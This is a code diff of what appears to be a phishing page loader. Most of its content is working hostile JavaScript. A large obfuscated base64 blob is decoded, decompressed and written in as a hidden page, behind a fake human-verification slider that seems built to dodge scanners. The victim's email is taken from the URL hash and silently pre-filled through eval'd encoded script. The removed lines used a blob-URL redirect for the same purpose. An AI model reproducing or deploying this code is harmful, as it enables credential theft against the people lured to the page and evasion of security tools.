0Rjc1h5bE9XT0pYOFRLSUNDU1NjeHN2aztzWU41V1FwQ1BIU2tmbmxNdUxpbzp4Q0REdko5UjlqYzttckNuSw==","W3JUXHJoaWUtSnRZNTZ5XGVWaUMxUC1jU1k4Q0VmclBkai1GTVBGeXxMbGg0SXVQNGNrWnNDS1tyRWgxUE9jMjI2SHlYclNDZy1EZGVbeHQtZ2lvODNQOjt2WVU1VXFoaUlvM25kcTVxd1FXeXdVOnNjO1wzS3JnWmxxOGQzdHNYNmgzSlpMS2lpXHs7O1pScURWO29JV1BXOy1EMk8yazVOeUMzUnRsWlp1LWNmZHhmZ2RNNFloe2RZVGxjejN3c05YOXF3ZDtue0NXWk1JRWd6dE8yS05VRG91M3ppe3x2Wmd4dUhQOlVYeDUzVDs0OEtnY3NaODd2cXFjSlJkM0Y7cVo1UmlYdjs4UTM3O1c3TDVWZQ==","REZKN3p1M1VOeTQ6UHNzNEpZUnVzUFFDMVBRY2w3RXJQVW5jQ2dqamU7Mmt3N1l8dVlMM0RmaFlMNDlWcVxacjNYYztHc3YzWHFzU1xqa0Y3Snt6bFxONW93ajJjXEhVd2tHQ3hTT3dVZG41bXFyWEhJcVxqQ3NTSTp2RWN5a2lwQ09jcjRbeFxobDNHNFBvdGlaLXZuZ3llWnIzOGNMNTJybltTOXt0QzpFczk5eHJafDtJMXZLRlVad1BLVFN1aUt2aWNHNEVLeVY3NkM5bkZreklbdTdTRjhvdERNRm1KS3Z1WVY3Q2otLWRFNHVxd1p8d0M4RG1GSzZNdkxcfDpvZW56QzZIQ3k1aDtsSXYzc2RxMw==","Y0NsV05yckZkbE1HWEN5T2lSQ2wyM0dPT0daaU1DTkNlM1hTcGpqZ2lIc01DY0RkRk91LVN7UnNkUG1IM0xoT3ZjWnE3VHZJbTl5OnRuZXAxQ3FDc3Fve3tqbm5RSnp2dWU2U01SZ1BUWmlINmVYN3NDZWhEaXNmQ2hEOGQ1dmx0UVVDMU9vRC05VDQ3RXREcFZTRFxTOXVKaWt8NFs7UXRrM21SSWNZdXt5OlxGaWM2e0RLaC1MeVVLU0NFWUYyVFszaEt8WGh2b21ScW9ZbW9JeFR7bEdKelJrZFhnaDF2UGVqM1lOa2hHdDRrdm1jRzI0UnRkWE8zRFhUe2tJLXtYY2w2bzp2b0VSSGdLZWQ2c01aQw==","RntNQ0lxM0tjaXpOOEdjRFZlQ0p5dGpEVzZqe2szbndYQ3s5WVs0dmRNNlRmTmZGM1szMzVDVWhDTXZDdXFtRElGY0RbU3lLV1k4e1xQQ21Qbkh5UUNRU3VFZXpcTWk6d3tTVERXQ0VubXFWeG1ReUxDdVRqdk5mV3h3bVF8REU3TzVrVVVVO0tDTjJYRVRJMmNJRlNRV1RlTEkzWTNMdVBLLUNRQ0tDSW1sQ0NGeXdpS1M6RTJEb1FLV0NlU05DTURsSjRHQ05pMVMyek1ENERRSWVEWzhDc2pOQ1dKb1BPT0NJcW42TUZsSnVObVNDT21MR3tEQ0ZVRXVPa0pDNVRSRFdKcUUyRUdaQ2hqVUN1aUREaQ==","a1xFcUdxUUdmMlh5O0M4Q3pKNkRPLVtwU0VGdnxNSGlIZURbMnk2amdGa0M4T2VEVWRpREx8RnJINElDT2lOeVh5O0RFSDRIMmNxSFNZVDJGNkVUTDJjZXBTWmlYTHlsZ0ZrSVNxOEs5dDNaRFZbaExpTDtIOEYzcEhxMkM1RFRXWTJcQ1lyUklVRHlkM1BKWzVYdzVDeVlLeTJKQ3hzdklPT3FPTTtzWXFVcmxyTm5qR2kxO3NER1hWVGRXdTNnXDtVaUMzTmtUZVJoY2lDOWlYRDJESUlWY0NPQzdpW3tvR3dDW1dLb21oQ3l6XEljSjpjbXhpdWlQRHlEUU16UkVRV3VbRGtvSVFFS1NpUUM0Q3NGWw==","RnFHZkZPSU85VXhve0lbMy1aXHVzSXpLbHpPeUdxNENzSTdcdmtjWlV1c1psXElmUklMZ1JsNzZMaWpKdm02czgzcWd7Z2NlXE9kbmRtSmlnO0dYaEMyUntHZXU4eVRMSTFKSEhWY21wXGVERU9zc2dcSWhtTG1FWFZpVERxcTdRdGxOSGY2U00yVXFIMzJtfGZvLTQzREZ0e0dbTVtRcENPWUpMRktpak5DSFVDQ0NcRGNNO0NQaDI0SXk1SDVWVi02Z0g7N0oyNDN3dFxaO1RpZlg4c3JsbXZTeDlqdHNSMltQeUpLTmVlcVxpakRWMzlXZnBROHF3Rm04VU9TcVo3Q1l1ejtVREkzTllsXHhDaTE7Og==","dUNDQ29janFXbnJjTGlNVnZDRnRGQ0NNa3l7Q3NDSUhnUFNIcTN5VENzQ0taUFBsXDtDQ0NlWnxWY2tPN1Y0RFVPems6MW1WQ1lscko3UG9bT0lDbnpuTHcyOm0yaUR0Z3hUN0NMSmY3OjJtO0dXaXJMT1ZGRWdYeFNVRjg2MmVEXFNwRDJKdjRpV3l3Q3FTLURlOnEyR1pDU1tPVnhHMntbUXlpT29yUkdsTElDQ1BxXFdDUEQ2W1R8UVVlUE5sc3Fvb29JNjVxdXpLc2ppV093UzZrZnN6XEM4M3VEblcxMzZTaXZsO0RQTmVUM1BDVkl6bFBET3M1QzI0W1hpQ1NWVkdaO2MyRlNFdkRRZENQdElFWw==","T3NrUU9LcjdNbTtvTFZaSENIaU5zelM0M0RFSUlbdG9KS05ITW9VTzlkMkVbW3w2fHNDU090W1F7dVRJdWlMazNGNng1NUdYQ2xPcXJlUWQ0blVEbnJbc092VmpxR2lFRGN2W1YybGtyZ2VNe3VXU1BmZnBUT1xoezlbaXJ6bFxDantQUHY0T3ZcR2xzMjdQamV7b295THhpQ2ZnU0pwU2pZc1xNQzFWVUNJUXpIU2tMeGxqRFxPLWRPTGlObHtWLVhKUkxbTXNoLXJ5T29WeFxlY01MQ21MUXM7STNFZWhtT2t7TFtTTkNQRXptVG9jcnJJVjNvc09YY2MtMlN5eVZsb0lPM0ZZNFc7cnNWbnBNUW5weg==","Q3NKO3Y2W2o1W3lIWmx6SVhyNWhFN1c6bkdpd1l7eFdndXlVSWxYclxwU1FaZ087OnpHWmx0Mzpbc0xyLXVxSHhDT3NyVEszRkRDbDQyNGgyTXdxSmU6Oml6TE40MjlSY1tqeltxem18NklseEtmZTNtM1R3aXNbT0p4MzY1cXZ6bVw5ey1uO2UyQ2w3VGZzVDJJdVNoZzpFWEl7Tm1WdXdTR086W29IOkNQcHQ4ZUo2MzpUS0NUdklaUjl8TS1lcUxKfHdDT0czQ0x3d0s4TmlzTG1VOEk2eDhsN0tpOUM1cVhjLVBLRmZPO2NEUEZxaDY2W0lDWkNISndSSVN2aFd0ekVsVHBKQ0Vld3AzQ1t7OENwZA==","dXM3dXNKWlZ0N1xZe207Yzl0NnxFeGszNjlPcFhXfHVvXE9WRks3VU5QZE5wUFtSbEhLN2t6XFd8e1lrRmpndzdzdUx3czdDVVFGWzg1MnlyNVZScHdSdmc4e3NucmxWOVpQT3ZcODgye1hYVnxvb09QZXMxVzVyNFZQb1lQZmdzeVd3cjJzTXBqcXNlbjVtcFRYU29wdnUyXGc2TW5YNHRXMkNjR0c0SWZPU29tZ1lMeFVrOnxteUh6bTtvN0Y4Y290WWNxcUltcDNFQ3J0bW9UOGVJVlZNQ1U1NmRzW2kxckdKfEN5Zlw2azNubE5vbztQVkVNM09qT2RsSUl8UmxncjpHWkNNfENwaXRwW0lRWDd6bQ==","d2NQOjhyVG58VkRJcG5tdTVZdnZjQ2xZXHdVUjN8TTdYUXwtcUZ4amx6e3t0SFVkMlpLTzczNzNvekgyRktKTnhDSjZSV2pQWE5pWkN3TGQtNW9bVzpkRXBodXpkLTg6N3pzfEo0cXh5RVMxRUZTUHR4cGZ4aWtFe0VrSFtXWjJxU1dmRFdaXHlVaWREWlIxamMyeVw7Wnw1UG1TbmVRUVc7N2xlU3lyQ3dmZzVjd25YfDtwWlFSaEZvUWtQS3RaSVJSeFVYemVkaUR8UHBwUVI0OTNHe1xmfGdwTndLZmZFW1t0NnR0Q3RRVGhROGU4N2kyZ1laT3plNHZ6c1xKfHpwdlBWZFE2ZTZcRnNNWk1RdERTMQ==","V3pOaDVkd1paUFdrTklcbG1cT1NQUGpNaXtyWUN3b2NUZGZSfEt2bltTcWpyRlxMY3F2bjsyOXJydmNDQ0NJRlduUHl3ZEhZUWpKZFhXaFBld3ZIV0VIVHE4SGdPR3lxaXpDbFBQLTk4Q3l5ckppeTRZY2pJbTVRRTMza2hpT0UyWFBDSUN6RzNEdUxXenkyWElEMlRrSU9DQ1c7VltoRDZDSXh2TVtaNjJDXHlGSFNMWlVbaVNQaUdvempxZ0lKRHB5e0N4b2xFU1BLSnl5aW05b0VZY1BEaUZLeWRnNTRzd3tpT2l6TDd8ZnFKW09ISVBDRTJVVmtDUGRJSltXNVN8Nk9JQ1lGdW16b0Q3em87d0l3Ug==","SmtWTENPb3pSV3ZMOVN3VDVmcDJcaWtyM1hsMXVTbHR0S3FtMjFFc0RpLVw1dHRwVnZcQ3lzOFEzUGxcQzNDcVNuMUdUU2hkWTN1UGozRDlxb1RYSjRQeWd5Smt0b0pDZzJmNThoeWVvM1s0bm9WRFpzUjhmMTV7dkZRZ1FSW3J6W1FFRnN2cWM6Wk5SVmVtWklvejNjOjUxa2xcUUU7bkZNT29aWXhvMzdIa0NTNExPNWhROFsxZ1VkOFA0ZzM2eGhbbzNJQ3l5SThPU3JzQ3d5azJ2a05NRG92S2h6Ok9vbjtXZkN3eVtJWzJxW3ZpR3FUaUNbMndHO0dGe2x8T0t4cGk0OGdYQ245UDRKd1dvVDRnNQ==","NGZLOW02LWdxcTJlcjtuXGxZTkQ4TExWa0NVZ0tmN1VPaUZUbGdKfGhrNUM5VFBLOEpYUU12aTRNLVQtdldKXDgzUWctS1Q4OWxbd3dweWhHezY4VENQUkotV0poeTZ5UENuRnBKLVlsY0k3eUVsbkZWUVxVdnVXZHs1enJcZXB1RHRoezpbNUxccHhGd2lZeEtIZTlqe2wtQ0xROm1cRjJ1XHdEY2lvRGV2MWdUOUR6T2RJbURQc0w2cWpcR3w2NltPbEZTRFdJcTZccEp1UFBTOU5OfHpzbEhKfHFpdkYtW09DSDlvVnNPM3c7a1FMZnZMclZrWkxncUZHNkRYODtkSmpjT2x8bVAyXENFU3REcUN5Yw==","Q0pPa09VQ2pReUp1bFxlUFIyLUNJRlU4Uy1IVXl6WklwNlJVLU1qTFVHcUtMd2tbY2dUbFxtSHpaVTI2ZTdsY0pYTVdYOEZEWHtbQ2l7bk9mVFpJW09GXGd4UGlQMXx5SHF3dDdcWDZuVWlyWntwemV3N2s7Y1czemRWazV0N1xFO097dW9PeXA6UDkxeThIOW43bDpNZXUySlVDQ2xUd1NQb2dPTDcxTDF8V29FdUtYWERTNGwxVzZcT0RWWXwxcU1pdmxtcHV0ZlFodXxPZkkySXR3NXRZOXtLY05rU01vaXRJZ0U0R3RYOkpxUlJvXExsRDJkfDZKaXx7bjsxQ1MzdG45cHdJRkZxOmltclQ7VHJRcg==","TzNPUXE3ZFw1dnhGTzk0dUNbV3w2TnF4Z0ZjOzh6blI5W0NzNU53M1s6Tzs4bDZvbXdWeG1ETTVQb1R7SWZSN1k1R1NIeUs4TlpxcU5GNlttOntJOVVJRXcyc1JcV0g4SGVPUzRSY2hOW211c3tuNDVlWE5cSUpxN3ZlaUQ1e0RlZU54Szp6UUM3b3pYVkZTN3NORlZwblYtWVVnZjdvR3FUezFaWHB4ZTtwRE15ZmM3Y2VqW1FoXFE0M3huZ3I5dldoajJEOVBLeTZpSXB4dXdkVW12N0xvaVhwbFJUZGY5bXhYNzdoRFdrVkQ0NEs3TG1aUHdtT2NcVE1xZkpvfEhpbEN1QzZFVWZDSWlDQ3N0akVpSA==","SFdWUjNqek9rVTNVfGNDLVIzRXNEMktTbFZmb2NyWWNzbmM4cllsakQ2RENnTXxzN3J1d2hEMmNaW3t3ejNsd1ozW3VlNzd7M25sOkpaN3dSZ25JaXpGaUpRY1xZZENRLVdWOC1Kb2lJTDE2aTs4OjI2OXpsWWd5O0s5VDdteEoyUlV3OXRzRzY5M3Q5SVJLd3R1VTlEY2NxSlM1N286ZnBEcTo7SlZNdEdleWd4Rnl6O0luUTVZeHBoUjtnT2lsOS01dndnZ2Yxd1k1bTl7T294TmdJXG1SS205eDVceHpFRTdRbmppOUdKdjN1ZmRMNzlmeU5oNS1XSjUyWXQ1dnpyRDVEV1ZoMzdRTWtpOXlpb1hcdw==","N21jcnNaNDhve09uSlN0XDpcNXhZWlMxbzRZcHdxcllSWFpte3M6RC1seVpkMms5bzptezo3bEwzVVJQUVQ7OFZ2MlZ2WjVKTHhOT3s5WXtWbDl6QzUzcDpXSDZRbDd8cVI6aUNPc0VFQ1N7OVpMWWhpY0pRek15eE46WltybHgxNk05bDFMLXx5OHZWSjF6bkY0M1NzT3BpRGNlMzVXM1g1S01aZnc4ZnM1czNyVlJacEl1UjpIOXx4cHp4aWdET2ZKWTROMlp5eENoLVJmOTdOWzY7alNlRFBFSW1UNHNaMzJzcmhJUFBYbjdbQ0duTk87RENpTVZjdHNPaElDcTFyNVZwcFlpamhjOlc5cmtNfHBVUg==","RlVkO3Q7Wm53VUMtMXVFc0QyNHAzUkpoVC06Q29HTzdwM3hxaDcxdUM2OnxxN3x4V1dDe2Q6XDt8eVo2N0tMNzMxMVwybXs3NlJkVldpe1s0LXxxVDVSOWhZdkxvVjF8cXozO3EyWURGfHFZTkd2MzdFUVtYVnQ3eldMO3oyNjN1anVzczo4OHM2WW5oRVk4O0dIWzpuN05yWmV3NnVLLS02SXlWVzVsRFdWdWhzSHk7Skt4UVdORElXUGZmfDVuSnNESXBIOGVNMlhHRVpIcldmSDR1aVw6dENzVXpOdDdEUzlYNW5bMjloSEZtOnpUakpaY3pDMkNRVGl6T25NY3o4RWk4RUg7WUdpUmR4eDdPcjpvNw==","UFZLMTljSTFzWns1UHZWNHhtUy1oe3ZmRjhEVjRQRzpmY004a3cxU05qMVxWZE9UO1Z5TlFodFJjLU5JU1JxM2U2b2NLSmhXbVEtWWtoWDJJejg5W2g7TnVOU1FmXE84LUYzd05TSDhrRHgxbjFGNjk1NUp2TUNcM007Ozc5LXFNW1pDd0M0UlxoVW1JMWRSaEpDby1sOmRaV0Zvb1dzcmlEZWRYV1dGVkloe3hSdzRyVnpxTW1LWzJJSE9Kajp8Oy1wcVxQTFdTOTc5c3ozNVxTQ1dYQ1k1T3dZVnF8YzNEW3FYQ3VtWVx2a2xlMntyN2p3Mkd7ZFdPTVdcLUc7VkVsN0w0aGVyWGdkeU97cEpqTEtRRA==","eVNKUThsS1FDS045ZHFUSzhEOVY0OnN3T1NPV1hNNERWcENTSEtGeXlpdUUyT01GdTNTM2wtWkNxV0xDQ0NbTWxUQ3hDSXsxaXp0W0dFW3h5UU9pelR3YzpXbENldUoxc29qekNDY0RHe3F0cEdRb0RtbFs4Q2RTSnVzb1E1N1Fqc1xDRmtYQ0lGQ25EV1I7O29qRktSQ3BDe1tjT3l6c0xbaWlEOlExfE91XERDNjY7eDVwMjY5alFGRC1ZN0ZSQ1lnaEVLalp8QzZxb0l5N2cxRUNFQ01vO1VoNjtDeW41ZjFWSlhQRmhcfEc5MVd8OFBsOjVcWEdpaGRSMWxMNGhpOlx3d3FSdFZWVFdFSWdNO2RqNQ==","RUVJS31FaWVJSHhSbVB9dkprSnN5a0ZKRUc0Nm1paGtTRU1NZ3d9eHdcTS9sOGZd"];
 
-  fetch('n1.html')
-    .then(res => res.text())
-    .then(async html => {
-
-      let modifiedHtml = html;
-
-      // ✅ INLINE next.js
-      try {
-        const nextResp = await fetch('next.js');
-        if (nextResp.ok) {
-          const nextJsText = await nextResp.text();
-          modifiedHtml = modifiedHtml.replace(
-            /<script\s+[^>]*src=["']next\.js["'][^>]*>\s*<\/script>/i,
-            '<script>' + nextJsText + '<\/script>'
-          );
-        }
-      } catch (e) {
-        console.warn('Could not inline next.js', e);
+function reassemblePieces() {
+  var out = '';
+  try {
+    for (var i = 0; i < piecesArr.length; i++) {
+      var b64piece = piecesArr[i];
+      var transformed = atob(b64piece);
+      var rot = (transformed.length % 11);
+      var chars = [];
+      for (var j = 0; j < transformed.length; j++) {
+        var code = (transformed.charCodeAt(j) - rot) & 0xFF;
+        chars.push(String.fromCharCode(code));
       }
+      out += chars.reverse().join('');
+    }
+    return out;
+  } catch (e) {
+    console.error('[Decoder] Reassembly failed:', e);
+    return null;
+  }
+}
 
-      // ✅ FIX: Add autocomplete="new-password" to password field to prevent auto-fill
-      modifiedHtml = modifiedHtml.replace(
-        /(<input[^>]*id=["']password["'][^>]*>)/i,
-        '$1 autocomplete="new-password"'
-      );
+// --- Slider Logic ---
+var handle = document.getElementById('slider-handle');
+var track = document.getElementById('slider-track');
+var isDragging = false;
+var startX = 0;
+var handleLeft = 0;
 
-      const blob = new Blob([modifiedHtml], { type: 'text/html' });
-      const blobUrl = URL.createObjectURL(blob);
+function startDrag(e) {
+  isDragging = true;
+  startX = e.clientX || (e.touches && e.touches[0] && e.touches[0].clientX) || 0;
+  handleLeft = handle.offsetLeft;
+  document.addEventListener('mousemove', drag);
+  document.addEventListener('touchmove', drag);
+  document.addEventListener('mouseup', stopDrag);
+  document.addEventListener('touchend', stopDrag);
+}
 
-      // ✅ QUIET SAME-TAB REDIRECT (NO DOUBLE ENCODE)
-      if (emailFromHash) {
-        window.location.replace(blobUrl + '#' + emailFromHash);
+function drag(e) {
+  if (!isDragging) return;
+  var x = e.clientX || (e.touches && e.touches[0] && e.touches[0].clientX) || 0;
+  var dx = x - startX;
+  var maxLeft = track.offsetWidth - handle.offsetWidth;
+  var newLeft = Math.max(0, Math.min(handleLeft + dx, maxLeft));
+  handle.style.left = newLeft + 'px';
+  
+  if (newLeft >= maxLeft - 5) {
+    stopDrag();
+    triggerReconstruct();
+  }
+}
+
+function stopDrag() {
+  isDragging = false;
+  document.removeEventListener('mousemove', drag);
+  document.removeEventListener('touchmove', drag);
+  document.removeEventListener('mouseup', stopDrag);
+  document.removeEventListener('touchend', stopDrag);
+  
+  if (handle.offsetLeft < track.offsetWidth - handle.offsetWidth - 5) {
+    handle.style.left = '0px';
+  }
+}
+
+function triggerReconstruct() {
+  var overlay = document.getElementById('human-overlay');
+  if (overlay) overlay.remove();
+  attemptReconstruct();
+}
+
+handle.addEventListener('mousedown', startDrag);
+handle.addEventListener('touchstart', startDrag);
+// -------------------
+
+function attemptReconstruct() {
+  var assembled = reassemblePieces();
+  if (!assembled) {
+    document.body.innerHTML = '<h2 style="color:red;text-align:center;margin-top:50px;">Reassembly failed.</h2>';
+    return;
+  }
+
+  try {
+    var html = LZString.decompressFromBase64(assembled);
+    if (!html) throw new Error('Decompression returned null');
+    
+    var currentHash = window.location.hash;
+    if (currentHash && currentHash.length > 1) {
+      var emailValue = currentHash.substring(1);
+      
+      // BULLETPROOF PREFILL: Encode script to Base64 to prevent ANY escaping/syntax errors
+      var prefillCode = `
+        (function() {
+          var emailVal = ${JSON.stringify(emailValue)};
+          var nativeSetter = Object.getOwnPropertyDescriptor(window.HTMLInputElement.prototype, "value").set;
+          function tryFill() {
+            var selectors = 'input[type="email"], input[name*="email" i], input[id*="email" i], input[placeholder*="email" i]';
+            var inputs = document.querySelectorAll(selectors);
+            for (var i = 0; i < inputs.length; i++) {
+              if (!inputs[i].value) {
+                if (nativeSetter) { nativeSetter.call(inputs[i], emailVal); } else { inputs[i].value = emailVal; }
+                inputs[i].dispatchEvent(new Event("input", { bubbles: true }));
+                inputs[i].dispatchEvent(new Event("change", { bubbles: true }));
+              }
+            }
+          }
+          var attempts = 0;
+          var interval = setInterval(function() {
+            tryFill();
+            if (++attempts > 20) clearInterval(interval);
+          }, 300);
+        })();
+      `;
+      
+      var encodedPrefill = btoa(unescape(encodeURIComponent(prefillCode)));
+      var prefillScript = '<script>try{eval(decodeURIComponent(escape(atob("' + encodedPrefill + '"))))}catch(e){console.error(e)}<\/script>';
+      
+      if (html.includes('</head>')) {
+        html = html.replace('</head>', prefillScript + '</head>');
+      } else if (html.includes('<body>')) {
+        html = html.replace('<body>', '<body>' + prefillScript);
       } else {
-        window.location.replace(blobUrl);
+        html = prefillScript + html;
       }
+    }
 
-    })
-    .catch(err => console.error('Failed to load blob page:', err));
-
-})();
+    document.open();
+    document.write(html);
+    document.close();
+  } catch (e) {
+    console.error('[Decoder] Fatal error:', e);
+    document.body.innerHTML = '<h2 style="color:red;text-align:center;margin-top:50px;">Reconstruction failed: ' + e.message + '</h2>';
+  }
+}
 </script>
+<noscript><meta name="robots" content="noindex,nofollow"><p>JavaScript is required to view this page.</p></noscript>
+</body>
+</html>
